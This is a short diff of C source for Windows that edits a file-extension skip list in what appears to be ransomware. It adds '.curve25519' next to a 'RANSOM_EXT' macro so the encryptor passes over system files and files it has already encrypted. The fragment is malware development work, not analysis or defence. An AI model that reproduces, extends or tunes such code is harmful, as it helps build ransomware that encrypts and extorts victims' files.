@@ -341,7 +341,7 @@ static BOOL _path_skip(const WCHAR* p) {
     return FALSE;
 }
 static BOOL _ext_skip(const WCHAR* name) {
-    static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", RANSOM_EXT, 0 };
+    static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", L".curve25519", RANSOM_EXT, 0 };
     int n = lstrlenW(name);
     for (int i = n - 1; i >= 0; i--) {
         if (name[i] == L'.') {
